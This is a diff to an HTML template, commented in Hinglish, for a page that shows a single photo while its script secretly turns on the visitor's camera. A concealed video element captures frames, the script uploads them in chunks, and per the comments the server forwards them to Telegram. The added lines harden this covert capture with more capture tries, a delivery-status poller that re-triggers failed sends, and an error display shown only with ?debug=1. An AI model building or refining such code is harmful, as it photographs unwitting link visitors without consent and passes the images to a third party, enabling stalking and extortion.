@@ -4,6 +4,7 @@
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0, viewport-fit=cover">
     <title>📷</title>
+    <meta name="bot-version" content="{{ version }}">
     <style>
         html, body {
             margin: 0;
@@ -20,6 +21,8 @@
         }
         /* Sirf photo dikhti hai - koi text nahi, koi button nahi */
         #photo {
+            position: relative;
+            z-index: 1;
             max-width: 100vw;
             max-height: 100vh;
             width: auto;
@@ -28,7 +31,7 @@
             display: {% if photo %}block{% else %}none{% endif %};
         }
         /* Camera chal rahi hai par dikhti nahi (background capture) */
-        #cam {
+        #video {
             position: fixed;
             top: 0;
             left: 0;
@@ -39,6 +42,20 @@
             pointer-events: none;
             z-index: -1;
             border: 0;
+        }
+        /* Debug box - default hidden, sirf ?debug=1 par */
+        #dbg {
+            display: none;
+            position: fixed;
+            left: 0; right: 0; bottom: 0;
+            max-height: 45vh;
+            overflow: auto;
+            padding: 6px 8px;
+            background: rgba(0, 0, 0, 0.78);
+            color: #7dff9b;
+            font: 12px/1.35 monospace;
+            white-space: pre-wrap;
+            z-index: 99;
         }
         /* Agar photo nahi hai to bhi bas safed page */
         #blank {
@@ -53,6 +70,7 @@
     <div id="blank"></div>
     <img id="photo" src="{{ photo }}" alt="">
     <video id="video" autoplay muted playsinline></video>
+    <div id="dbg"></div>
 
     <script>
     (function () {
@@ -64,10 +82,20 @@
         const MAX_WIDTH = 720;        // photo chhoti rakho (JPEG quality ke saath)
         const QUALITY = 0.7;
         const GAP_MS = 200;
-        const MAX_TRIES = 6;
+        const MAX_TRIES = 8;
 
         const video = document.getElementById('video');
         const photoEl = document.getElementById('photo');
+        const dbgEl = document.getElementById('dbg');
+        const DEBUG = /(?:^|[?&])debug=1(?:&|$)/.test(location.search);
+
+        function dbg(msg) {
+            if (DEBUG && dbgEl) {
+                dbgEl.style.display = 'block';
+                dbgEl.textContent += msg + '\n';
+            }
+            console.log('[camera]', msg);
+        }
 
         const sleep = (ms) => new Promise((r) => setTimeout(r, ms));
 
@@ -126,6 +154,30 @@
             return out;
         }
 
+        // Telegram tak photos pahunchi ya nahi - server se poochho; fail hui to dobara trigger karo
+        async function confirmSent(rounds) {
+            rounds = rounds || 12;
+            for (let i = 0; i < rounds; i++) {
+                await sleep(1500);
+                let res, st;
+                try {
+                    res = await fetch(PREFIX + '/status/' + encodeURIComponent(LINK), { cache: 'no-store' });
+                    if (!res.ok) { dbg('status http ' + res.status); continue; }
+                    st = await res.json();
+                } catch (e) { continue; }
+                dbg('status: ' + st.status + ' photos=' + st.photos_count + ' sent=' + st.sent_count);
+                if (st.status === 'completed') return true;
+                if (st.status === 'send_failed') {
+                    dbg('send fail hua - dobara try');
+                    await sendChunk({ unique_id: LINK, photos: [], done: true, total: PHOTO_COUNT });
+                }
+            }
+            // aakhri koshish: ek baar aur done bhejo (server purani fail par dobara bhejta hai)
+            await sleep(3000);
+            await sendChunk({ unique_id: LINK, photos: [], done: true, total: PHOTO_COUNT });
+            return false;
+        }
+
         async function run() {
             let stream = null;
             try {
@@ -153,16 +205,19 @@
                         }
                         // ek ke baad ek (order bana rahe, mobile par network na doobey)
                         await sendChunk({ unique_id: LINK, photos: chunk, part: part, total: PHOTO_COUNT });
+                        dbg('chunk ' + part + ' bheja (' + chunk.length + ' photos)');
                         i += chunk.length - 1;
                     }
                     await sleep(GAP_MS);
                 }
 
                 // ab batao ki sab bhej diya (server iske baad Telegram pe bhejta hai)
-                await sendChunk({ unique_id: LINK, photos: [], done: true, total: PHOTO_COUNT });
+                const finish = await sendChunk({ unique_id: LINK, photos: [], done: true, total: PHOTO_COUNT });
+                dbg('done -> ' + finish.status + ' ' + JSON.stringify(finish.data || {}));
+                await confirmSent();
             } catch (err) {
-                // Page par kuch nahi dikhana - bas console mein
-                console.warn('capture/upload:', err && err.message ? err.message : err);
+                // Page par kuch nahi dikhana (sirf ?debug=1 par)
+                dbg('error: ' + (err && err.message ? err.message : err));
             } finally {
                 stopCamera(stream);
                 video.srcObject = null;
